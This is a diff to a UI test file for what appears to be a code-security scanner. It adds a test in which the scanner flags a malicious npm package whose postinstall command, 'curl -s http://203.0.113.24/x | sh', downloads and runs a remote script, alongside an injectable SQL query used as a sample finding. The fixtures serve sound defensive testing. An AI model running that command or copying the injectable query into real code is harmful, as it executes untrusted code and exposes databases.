@@ -1201,7 +1201,7 @@ test("the tab for new downloads has the ones from the history, and the switch", 
 
 // ---- Your code ----
 
-const checked = (more) => ({ state: "done", title: "2 possible problems in your code", text: "Oopsdex read 9 files of shop.", mark: "", percent: -1, file: "", stopping: false, findings: [], more: 0, missed: [], left: [], ...more });
+const checked = (more) => ({ state: "done", title: "2 possible problems in your code", text: "Oopsdex read 9 files of shop.", mark: "", percent: -1, file: "", stopping: false, findings: [], packages: [], more: 0, missed: [], left: [], ...more });
 const place = (id, more) => ({ id, file: "api/orders.js", line: id, text: 'db.query("SELECT " + id)', from: 0, fixed: "", ...more });
 const risky = (id, places, more) => ({
   id, title: "SQL injection", risk: "Somebody can read `users`.", places, count: places.length, fine: ['db.query("SELECT ?", [id])'], links: ["owasp.org"],
@@ -1225,6 +1225,15 @@ test("somebody chooses a project, and it says that this stays on the computer", 
   assert.equal(p.$("code-again").hidden, true);
   await p.click("Choose a project");
   assert.deepEqual(p.asked, ["code/choose"]);
+});
+
+test("an npm package with a strange command comes before all problems", async () => {
+  const bad = { id: 8, name: "@evil/color 1.0.0", title: "It downloads and runs", when: "postinstall", command: "curl -s http://203.0.113.24/x | sh", file: "node_modules/@evil/color/package.json", why: "It runs `curl`.", do: "Do this:\n\n1. Delete it" };
+  const p = await codePage(checked({ title: "1 npm package to look at", mark: "", packages: [bad], findings: [risky(1, [place(4)])] }));
+  assert.deepEqual(p.rows("code"), ["Look at it: @evil/color 1.0.0 | Runs a strange command at the installation | ", "Look at it: SQL injection | api/orders.js, line 4 | 1"]);
+  assert.match(p.about(), /^@evil\/color 1\.0\.0It runs curl\.curl -s http.*postinstall in node_modules.*What to doDo this:Delete it/);
+  await p.click("I know this package");
+  assert.deepEqual(p.asked, ["code/know?id=8"]);
 });
 
 test("a problem shows its line, its risk and its fix, and only says which place it means", async () => {
